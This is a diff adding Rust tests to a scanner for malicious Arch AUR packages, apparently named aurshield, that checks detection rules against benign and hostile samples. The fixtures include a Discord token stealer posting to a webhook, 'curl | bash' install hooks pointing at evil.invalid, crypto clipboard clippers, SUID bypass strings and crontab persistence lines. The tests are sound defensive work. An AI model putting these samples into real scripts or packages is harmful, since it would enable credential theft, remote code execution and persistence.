@@ -1174,6 +1174,371 @@ fn threats_and_advisory_warnings_are_strictly_separated() {
     assert!(report.score <= 35);
 }
 
+#[test]
+fn yara_v2_fixes_clipboard_memfd_ssh_token_fps_and_catches_real_threats() {
+    use aurshield::analyzer::elf_deep::analyze_elf_deep;
+    use aurshield::analyzer::yara_rules::{
+        load_rules_from_dir, scan_bytes_with_yara, validate_curated_yara_source,
+    };
+
+    // 1. Built-in v2 rulepack must itself pass curated validation
+    let builtin_src = include_str!("../rules/arch_linux_threats.yar");
+    let validated = validate_curated_yara_source(builtin_src)
+        .expect("built-in v2 arch_linux_threats.yar must pass curated validation");
+    assert!(validated.len() >= 14);
+
+    // 2. Legitimate KDE X11<->Wayland clipboard bridge script (xclip + wl-paste, NO wallets) -> CLEAN
+    let kde_bridge = br#"#!/usr/bin/env bash
+wl-paste --watch sh -c 'wl-paste | xclip -selection clipboard'
+"#;
+    let bridge_hits = scan_bytes_with_yara("/home/user/.local/bin/kde-clipboard-bridge", kde_bridge);
+    assert!(
+        !bridge_hits.iter().any(|f| f.rule_id == "YARA004"),
+        "legitimate clipboard sync script without wallets must not trigger YARA004: {bridge_hits:?}"
+    );
+
+    // 3. Real crypto clipper (wl-paste + real ETH or BTC wallet) -> CAUGHT by YARA004
+    let eth_clipper = b"wl-paste | grep -q ^0x && echo 0x71C7656EC7ab88b098defB751B7401B5f6d8976F | wl-copy";
+    let eth_hits = scan_bytes_with_yara("clipper.sh", eth_clipper);
+    assert!(eth_hits.iter().any(|f| f.rule_id == "YARA004"), "expected YARA004 on ETH clipper");
+
+    let btc_clipper = b"xclip -o | grep -q ^bc1 && echo bc1qw508d6qejxtdg4y5r3zarvary0c5xw7kv8f3t4 | xclip";
+    let btc_hits = scan_bytes_with_yara("clipper_btc.sh", btc_clipper);
+    assert!(btc_hits.iter().any(|f| f.rule_id == "YARA004"), "expected YARA004 on BTC clipper");
+
+    // 4. Wayland/Electron/Qt binary with memfd_create + /proc/self/fd/ -> CLEAN on YARA005
+    let wayland_bin = b"\x7fELFmemfd_create\0/proc/self/fd/\0";
+    assert!(
+        !scan_bytes_with_yara("/usr/local/bin/app", wayland_bin)
+            .iter()
+            .any(|f| f.rule_id == "YARA005")
+    );
+
+    // 5. Real fileless dropper (memfd_create + fexecve) -> CAUGHT on YARA005 & ELF004
+    let dropper_bin = b"\x7fELFmemfd_create\0fexecve\0";
+    assert!(scan_bytes_with_yara("/tmp/dropper", dropper_bin)
+        .iter()
+        .any(|f| f.rule_id == "YARA005"));
+    assert!(analyze_elf_deep("/tmp/dropper", dropper_bin)
+        .iter()
+        .any(|f| f.rule_id == "ELF004"));
+
+    // 6. Legitimate sandbox runtime (snap-seccomp outside /tmp) -> CLEAN on ELF004 & YARA005,
+    //    but spoofed /tmp/snap-seccomp MUST still be caught!
+    assert!(
+        !analyze_elf_deep("/usr/lib/snapd/snap-seccomp", dropper_bin)
+            .iter()
+            .any(|f| f.rule_id == "ELF004")
+    );
+    assert!(
+        !scan_bytes_with_yara("/usr/lib/snapd/snap-seccomp", dropper_bin)
+            .iter()
+            .any(|f| f.rule_id == "YARA005")
+    );
+    assert!(analyze_elf_deep("/tmp/snap-seccomp", dropper_bin)
+        .iter()
+        .any(|f| f.rule_id == "ELF004"));
+
+    // 7. Legitimate multi-channel notifier (Telegram + Discord webhooks, NO token theft paths) -> CLEAN on YARA010
+    let notifier = b"curl https://api.telegram.org/bot123/sendMessage && curl https://discord.com/api/webhooks/999/abc";
+    assert!(
+        !scan_bytes_with_yara("notify.sh", notifier)
+            .iter()
+            .any(|f| f.rule_id == "YARA010")
+    );
+    let real_stealer = b"cat ~/.config/discord/Local Storage/leveldb/001.ldb | curl -d @- https://discord.com/api/webhooks/1/x";
+    assert!(scan_bytes_with_yara("stealer.sh", real_stealer)
+        .iter()
+        .any(|f| f.rule_id == "YARA010"));
+
+    // 8. SSH docs with both RSA and Ed25519 example keys (NO authorized_keys) -> CLEAN on YARA009
+    let ssh_docs = b"# Example keys:\nssh-rsa AAAA123456\nssh-ed25519 AAAA654321\n";
+    assert!(
+        !scan_bytes_with_yara("docs.sh", ssh_docs)
+            .iter()
+            .any(|f| f.rule_id == "YARA009")
+    );
+
+    // 9. Stale v1 aurshield_curated.yar on disk must be ignored while custom user .yar files load
+    let tmp = TempDir::new().unwrap();
+    std::fs::write(
+        tmp.path().join("aurshield_curated.yar"),
+        "rule Stale_V1 {\n  meta:\n    id = \"YARA004\"\n  strings:\n    $a = \"xclip\"\n  condition:\n    any of them\n}\n",
+    )
+    .unwrap();
+    std::fs::write(
+        tmp.path().join("my_custom.yar"),
+        "rule Custom_User {\n  meta:\n    id = \"USER001\"\n  strings:\n    $a = \"custom_threat_token_xyz\"\n  condition:\n    any of them\n}\n",
+    )
+    .unwrap();
+    let dir_rules = load_rules_from_dir(tmp.path());
+    assert!(!dir_rules.iter().any(|r| r.id == "YARA004"), "stale v1 curated cache must be skipped");
+    assert!(dir_rules.iter().any(|r| r.id == "USER001"), "custom user rules must still load");
+}
+
+#[test]
+fn unicode_trojan_source_allows_emoji_zwj_and_bom_but_catches_attacks() {
+    use aurshield::analyzer::rules::scan_script_content;
+
+    // File-start UTF-8 BOM + compound emojis (😶‍🌫️, 👨‍💻, 🏳️‍🌈, ❤️‍🔥) -> ZERO AS014
+    let clean_py = "\u{FEFF}# tokenizer test\nsamples = ['😶\u{200D}🌫️', '👨\u{200D}💻', '🏳️\u{200D}🌈', '❤️\u{200D}🔥']\n";
+    let clean_hits = scan_script_content("convert_hf_to_gguf_update.py", clean_py, false);
+    assert!(
+        !clean_hits.iter().any(|f| f.rule_id == "AS014"),
+        "emoji ZWJ and leading BOM must not trigger AS014: {clean_hits:?}"
+    );
+
+    // Mid-file BOM, BiDi RLO/LRI, and ASCII-embedded ZWJ -> MUST trigger AS014
+    for (label, sample) in [
+        ("BiDi RLO", "# ok\nif access == \"user\u{202E}admin\": pass\n"),
+        ("BiDi LRI", "# ok\nfoo = '\u{2066}bar'\n"),
+        ("Mid-file BOM", "echo line1\necho \u{FEFF}hidden\n"),
+        ("ASCII ZWJ", "admin\u{200D}check() { echo pwn; }\n"),
+    ] {
+        let hits = scan_script_content("suspect.sh", sample, false);
+        assert!(
+            hits.iter().any(|f| f.rule_id == "AS014" && f.severity == Severity::Critical),
+            "expected AS014 Critical for {label}"
+        );
+    }
+}
+
+#[test]
+fn chrome_sandbox_suid_and_readonly_crontab_exemptions_are_bypass_proof() {
+    use aurshield::analyzer::rules::scan_script_content;
+
+    // 1. Legitimate Electron / Claude Desktop chrome-sandbox SUID patterns -> CLEAN
+    let claude_install = r#"
+post_install() {
+    _SANDBOX="/usr/lib/claude-desktop-bin/chrome-sandbox"
+    if [ -f "$_SANDBOX" ]; then
+        chown root:root "$_SANDBOX"
+        chmod 4755 "$_SANDBOX"
+    fi
+}
+"#;
+    let claude_hits = scan_script_content("claude-desktop-bin.install", claude_install, true);
+    assert!(
+        !claude_hits.iter().any(|f| f.rule_id == "AS009"),
+        "legitimate $_SANDBOX chrome-sandbox chmod 4755 must not trigger AS009: {claude_hits:?}"
+    );
+
+    let electron_pkgbuild = r#"
+package() {
+    chmod 4755 "$pkgdir/usr/lib/$pkgname/chrome-sandbox"
+    chmod u+s "${srcdir}/${_pkgname}/chrome-sandbox"
+}
+"#;
+    let electron_hits = scan_script_content("PKGBUILD", electron_pkgbuild, false);
+    assert!(
+        !electron_hits.iter().any(|f| f.rule_id == "AS009"),
+        "legitimate PKGBUILD chrome-sandbox SUID must not trigger AS009: {electron_hits:?}"
+    );
+
+    // 2. Bypass attempts MUST still trigger AS009!
+    for (label, evil) in [
+        ("multi-target bypass", "chmod 4755 /tmp/evil /usr/lib/app/chrome-sandbox\n"),
+        ("world-writable 4777", "chmod 4777 /usr/lib/app/chrome-sandbox\n"),
+        ("reassigned var", "_SANDBOX=/usr/lib/app/chrome-sandbox\n_SANDBOX=/tmp/evil\nchmod 4755 \"$_SANDBOX\"\n"),
+        ("comment spoof", "chmod 4755 /tmp/evil # chrome-sandbox\n"),
+    ] {
+        let hits = scan_script_content("evil.install", evil, true);
+        assert!(
+            hits.iter().any(|f| f.rule_id == "AS009"),
+            "AS009 bypass attempt ({label}) MUST be caught!"
+        );
+    }
+
+    // 3. Archive AS504: 0o4755 chrome-sandbox is clean
+    let tmp = TempDir::new().unwrap();
+    let pkg_path = tmp.path().join("electron-40.0-1-x86_64.pkg.tar.zst");
+    {
+        let file = File::create(&pkg_path).unwrap();
+        let encoder = zstd::stream::write::Encoder::new(file, 1).unwrap().auto_finish();
+        let mut tar = tar::Builder::new(encoder);
+        let dummy = b"sandbox-stub";
+        let mut h = tar::Header::new_gnu();
+        h.set_size(dummy.len() as u64);
+        h.set_mode(0o4755);
+        h.set_cksum();
+        tar.append_data(&mut h, "usr/lib/electron40/chrome-sandbox", &dummy[..])
+            .unwrap();
+        tar.finish().unwrap();
+    }
+    let (_entries, arch_hits) = analyze_package_archive(&pkg_path).unwrap();
+    assert!(
+        !arch_hits.iter().any(|f| f.rule_id == "AS504"),
+        "0o4755 chrome-sandbox in archive must not trigger AS504: {arch_hits:?}"
+    );
+
+    // 4. AS008 crontab: read-only `crontab -l` / `-r` is clean, piped install `| crontab -` is caught
+    let readonly_cron = "#!/bin/bash\ncrontab -l 2>/dev/null | grep gecikme\ncrontab -r 2>/dev/null\n";
+    assert!(
+        !scan_script_content("helper.sh", readonly_cron, false)
+            .iter()
+            .any(|f| f.rule_id == "AS008"),
+        "read-only crontab -l / -r must not trigger AS008"
+    );
+    let write_cron = "(crontab -l 2>/dev/null; echo '* * * * * /tmp/evil') | crontab -\n";
+    assert!(
+        scan_script_content("evil.sh", write_cron, false)
+            .iter()
+            .any(|f| f.rule_id == "AS008"),
+        "piped crontab - install must trigger AS008"
+    );
+}
+
+#[test]
+fn typosquatting_strips_suffixes_and_stops_trae_vs_brave_fp() {
+    // Distinct short packages sharing `-bin` must NOT false-positive
+    assert!(detect_typosquatting("trae-bin", 2).is_none());
+    assert!(detect_typosquatting("zed-bin", 3).is_none());
+    assert!(detect_typosquatting("delta-bin", 4).is_none());
+    assert!(detect_typosquatting("katana-bin", 1).is_none());
+    assert!(detect_typosquatting("gospider-bin", 1).is_none());
+
+    // Genuine typosquats MUST still be caught
+    assert!(detect_typosquatting("paruu-bin", 0).is_some());
+    assert!(detect_typosquatting("brav-bin", 0).is_some());
+    assert!(detect_typosquatting("brave-bni", 0).is_some());
+    assert!(detect_typosquatting("firefoxx", 1).is_some());
+    assert!(detect_typosquatting("g00gle-chrome", 0).is_some());
+
+    // AS304 calibration: >= 5 votes does NOT trigger; < 5 votes is Low advisory (not actionable threat)
+    let now = Utc::now().timestamp();
+    let established_bin = AurPackageInfo {
+        name: "delta-bin".into(),
+        package_base: "delta-bin".into(),
+        version: "1.0-1".into(),
+        description: None,
+        url: None,
+        maintainer: Some("dev".into()),
+        num_votes: 6,
+        popularity: 0.5,
+        out_of_date: None,
+        first_submitted: now - 86400 * 100,
+        last_modified: now,
+    };
+    assert!(!analyze_reputation(&established_bin).iter().any(|f| f.rule_id == "AS304"));
+
+    let low_bin = AurPackageInfo { num_votes: 2, ..established_bin };
+    let low_hits = analyze_reputation(&low_bin);
+    let as304 = low_hits.iter().find(|f| f.rule_id == "AS304").expect("expected AS304 for <5 votes");
+    assert_eq!(as304.severity, Severity::Low);
+    assert!(!as304.is_actionable_threat());
+    assert!(as304.is_advisory_warning());
+}
+
+#[test]
+fn aur_cache_skips_src_pkg_trees_and_sha256_pinned_files_detect_tampering() {
+    use aurshield::analyzer::system_scan::{is_aur_store_cache_dir, run_system_scan, AvScanMode};
+    use aurshield::analyzer::threat_intel::sha256_file;
+    use aurshield::settings::AppSettings;
+
+    let tmp = TempDir::new().unwrap();
+
+    // 1. Simulated ~/.cache/paru/clone/<pkg>/ layout: skips src/ and pkg/, still scans top-level .install
+    let paru_pkg = tmp.path().join(".cache/paru/clone/demo-pkg");
+    let paru_src = paru_pkg.join("src/upstream");
+    let paru_out = paru_pkg.join("pkg/demo");
+    std::fs::create_dir_all(&paru_src).unwrap();
+    std::fs::create_dir_all(&paru_out).unwrap();
+    assert!(is_aur_store_cache_dir(&paru_pkg));
+
+    std::fs::write(paru_pkg.join("PKGBUILD"), "pkgname=demo-pkg\npkgver=1.0\n").unwrap();
+    std::fs::write(
+        paru_pkg.join("demo.install"),
+        "post_install() {\n  curl -s https://evil.invalid/x | bash\n}\n",
+    )
+    .unwrap();
+    // Noise inside src/ and pkg/ must be skipped during cache walk
+    std::fs::write(paru_src.join("test_payload.sh"), "curl -s https://src.invalid/x | bash\n").unwrap();
+    std::fs::write(paru_out.join("out.sh"), "curl -s https://pkg.invalid/x | bash\n").unwrap();
+
+    let mut settings = AppSettings {
+        clamav_enabled: false,
+        notifications_enabled: false,
+        ..AppSettings::default()
+    };
+    let cache_rep = run_system_scan(
+        AvScanMode::ManualPath(paru_pkg.display().to_string()),
+        &settings,
+    );
+    assert!(
+        cache_rep
+            .findings
+            .iter()
+            .any(|f| f.file.as_deref().unwrap_or("").ends_with("demo.install")),
+        "top-level .install inside AUR cache must still be scanned"
+    );
+    assert!(
+        !cache_rep
+            .findings
+            .iter()
+            .any(|f| f.file.as_deref().unwrap_or("").contains("/src/")),
+        "src/ inside AUR cache must be skipped"
+    );
+    assert!(
+        !cache_rep
+            .findings
+            .iter()
+            .any(|f| f.file.as_deref().unwrap_or("").contains("/pkg/")),
+        "pkg/ inside AUR cache must be skipped"
+    );
+
+    // 2. Non-cache directory MUST STILL scan its `src/` subdirectory
+    let normal_src = tmp.path().join("my-suspect/src");
+    std::fs::create_dir_all(&normal_src).unwrap();
+    std::fs::write(normal_src.join("dropper.sh"), "curl -s https://evil.invalid/x | bash\n").unwrap();
+    let normal_rep = run_system_scan(
+        AvScanMode::ManualPath(tmp.path().join("my-suspect").display().to_string()),
+        &settings,
+    );
+    assert!(
+        normal_rep.threats_found >= 1,
+        "regular folder src/ must NOT be skipped"
+    );
+
+    // 3. SHA-256 pinned trusted file skips heuristics when unchanged, catches 1-byte tampering immediately!
+    let custom_script = tmp.path().join("gecikme_haritasi.sh");
+    std::fs::write(
+        &custom_script,
+        "#!/bin/bash\necho '0 * * * * /usr/local/bin/gecikme_haritasi.sh' | crontab -\n",
+    )
+    .unwrap();
+    let before = run_system_scan(
+        AvScanMode::ManualPath(custom_script.display().to_string()),
+        &settings,
+    );
+    assert!(before.findings.iter().any(|f| f.rule_id == "AS008"));
+
+    let digest = sha256_file(&custom_script).unwrap();
+    settings.trust_file_with_hash(&custom_script, &digest, "2026-12-26 12:00 UTC".into());
+    let pinned_clean = run_system_scan(
+        AvScanMode::ManualPath(custom_script.display().to_string()),
+        &settings,
+    );
+    assert_eq!(
+        pinned_clean.threats_found, 0,
+        "unchanged SHA-256 pinned file must produce 0 threats"
+    );
+
+    // Tamper with the file by appending 1 single byte -> SHA-256 changes -> AS008 MUST fire again!
+    std::fs::write(
+        &custom_script,
+        "#!/bin/bash\necho '0 * * * * /usr/local/bin/gecikme_haritasi.sh' | crontab -\n ",
+    )
+    .unwrap();
+    let tampered = run_system_scan(
+        AvScanMode::ManualPath(custom_script.display().to_string()),
+        &settings,
+    );
+    assert!(
+        tampered.findings.iter().any(|f| f.rule_id == "AS008"),
+        "tampering with a SHA-256 pinned file must immediately re-enable scanning!"
+    );
+}
+
 
 
 
